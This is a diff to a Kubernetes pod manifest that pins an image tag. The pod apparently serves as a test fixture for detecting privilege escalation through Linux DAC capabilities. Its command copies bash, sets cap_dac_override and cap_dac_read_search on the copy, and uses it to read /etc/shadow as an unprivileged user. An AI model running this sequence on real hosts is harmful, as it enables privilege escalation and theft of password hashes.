@@ -6,7 +6,7 @@ spec:
   restartPolicy: Never
   containers:
   - name: potential-privilege-escalation-via-linux-dac-permissions
-    image: angelrita/base-ubuntu:latest
+    image: angelrita/base-ubuntu:1.0.0
     #imagePullPolicy: Never
     command: ['sh']
     args: ['-c', "cp /bin/bash /tmp/testbash; setcap cap_dac_override,cap_dac_read_search+ep /tmp/testbash; sudo -u test /tmp/testbash -c cat /etc/shadow; sleep infinity"]
